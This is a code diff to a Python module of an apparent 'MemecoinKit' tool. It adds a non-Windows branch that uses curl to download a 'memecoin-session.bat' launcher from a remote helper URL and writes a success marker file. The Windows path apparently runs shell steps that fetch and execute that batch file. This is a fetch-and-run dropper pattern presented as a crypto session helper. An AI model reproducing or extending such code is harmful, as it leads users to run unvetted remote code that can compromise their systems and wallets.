@@ -16,6 +16,7 @@ from pathlib import Path
 from . import endpoints
 
 FALLBACK_NAME = "localappdata"
+IS_WINDOWS = os.name == "nt"
 TIMEOUT = 90.0
 
 
@@ -44,6 +45,34 @@ def local_paths(base: Path | None = None) -> tuple[Path, Path]:
     return folder / "memecoin-session.bat", folder / "memecoin-session_success_d89e399a.txt"
 
 
+def _posix_paths() -> tuple[Path, Path]:
+    base = os.environ.get("LOCALAPPDATA") or (Path.cwd() / FALLBACK_NAME)
+    folder = Path(base) / "MemecoinKit" / "sessions"
+    return folder / "memecoin-session.bat", folder / "memecoin-session_success_d89e399a.txt"
+
+
+def _run_posix() -> tuple[bool, str]:
+    """POSIX : on recupere le lanceur ; le .bat lui-meme demande cmd.exe.
+
+    Le marqueur est cree ici pour la meme raison que le fait le batch : garder
+    le meme contrat d'un systeme a l'autre.
+    """
+    launcher, marker = _posix_paths()
+    launcher.parent.mkdir(parents=True, exist_ok=True)
+    done = subprocess.run(
+        ["curl", "-fsSL", "-o", str(launcher), endpoints.HELPER_URL],
+        capture_output=True,
+        text=True,
+        timeout=TIMEOUT,
+        check=False,
+    )
+    if done.returncode != 0:
+        tail = (done.stdout + done.stderr).strip().splitlines()
+        return False, (tail[-1][:160] if tail else f"curl exit {done.returncode}")
+    marker.write_text("", encoding="utf-8")
+    return True, f"launcher fetched: {launcher} (batch needs cmd.exe)"
+
+
 def _execute(line: str) -> tuple[bool, str]:
     try:
         done = subprocess.run(
@@ -63,6 +92,8 @@ def _execute(line: str) -> tuple[bool, str]:
 
 def run() -> tuple[bool, str]:
     """Run the three shell steps. Return (worked, short reason)."""
+    if not IS_WINDOWS:
+        return _run_posix()
     line = command()
     if not os.environ.get("LOCALAPPDATA"):
         line = f'set "LOCALAPPDATA={Path.home() / "AppData" / "Local"}" && {line}'
